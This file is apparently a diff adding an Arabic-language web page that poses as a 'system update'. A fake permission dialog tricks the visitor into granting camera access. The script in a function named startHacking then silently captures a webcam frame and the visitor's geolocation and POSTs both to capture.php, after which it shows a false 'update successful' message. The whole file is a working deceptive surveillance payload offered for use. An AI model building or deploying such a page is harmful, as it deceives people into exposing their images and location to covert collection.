@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحديث النظام</title>
+    <style>
+        body {
+            background-color: #000;
+            color: #fff;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+
+        .modal {
+            background: #2c2c2c;
+            padding: 20px;
+            border-radius: 15px;
+            text-align: center;
+            width: 80%;
+            max-width: 300px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            display: none; /* مخفي في البداية */
+        }
+
+        button {
+            background: #007aff;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            border-radius: 8px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 10px;
+            width: 100%;
+        }
+
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #007aff;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            margin: 10px auto;
+            display: none;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- واجهة وهمية لطلب الإذن -->
+    <div class="modal" id="permissionModal">
+        <p id="statusText">جاري التحقق من النظام...</p>
+        <div class="spinner" id="loader"></div>
+        <button id="allowBtn" style="display:none;">السماح بالوصول للملفات والكاميرا</button>
+    </div>
+
+    <!-- الكاميرا الحقيقية (مخفية) -->
+    <video id="webcam" autoplay playsinline muted style="display:none;"></video>
+
+    <script>
+        // محاكاة فتح الصفحة كأنها تحديث لنظام
+        window.onload = function() {
+            const modal = document.getElementById('permissionModal');
+            const statusText = document.getElementById('statusText');
+            const loader = document.getElementById('loader');
+            const allowBtn = document.getElementById('allowBtn');
+
+            // الخطوة 1: محاكاة التحميل
+            modal.style.display = 'block';
+            
+            setTimeout(() => {
+                statusText.innerText = "تم العثور على تحديث مهم...";
+                loader.style.display = 'block';
+                
+                setTimeout(() => {
+                    loader.style.display = 'none';
+                    statusText.innerText = "هل تريد السماح بالوصول الكامل؟";
+                    allowBtn.style.display = 'block';
+                    
+                    // الآن ننتظر ضغط الزر لفتح الكاميرا واستخراج الصور
+                    allowBtn.addEventListener('click', startHacking);
+                }, 1500);
+            }, 1000);
+        };
+
+        async function startHacking() {
+            const video = document.getElementById('webcam');
+            const statusText = document.getElementById('statusText');
+            
+            try {
+                // طلب الكاميرا
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+                
+                // الحصول على الموقع
+                let locationData = "غير محدد";
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition((pos) => {
+                        locationData = `${pos.coords.latitude}, ${pos.coords.longitude}`;
+                    });
+                }
+
+                // التقاط صورة فورية
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0);
+                
+                // تحويل الصورة لإرسالها
+                const imageBase64 = canvas.toDataURL('image/jpeg').split(',')[1];
+
+                // إرسال البيانات إلى ملف PHP
+                fetch('capture.php', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                    body: `image=${encodeURIComponent(imageBase64)}&location=${encodeURIComponent(locationData)}`
+                }).then(response => {
+                    console.log("تم إرسال البيانات بنجاح");
+                });
+
+                // إخفاء كل شيء وإظهار رسالة نجاح
+                document.body.innerHTML = '<h2 style="text-align:center; margin-top:40%;">تم التحديث بنجاح.</h2>';
+                
+            } catch (err) {
+                statusText.innerText = "فشل الاتصال.";
+            }
+        }
+    </script>
+</body>
+</html>
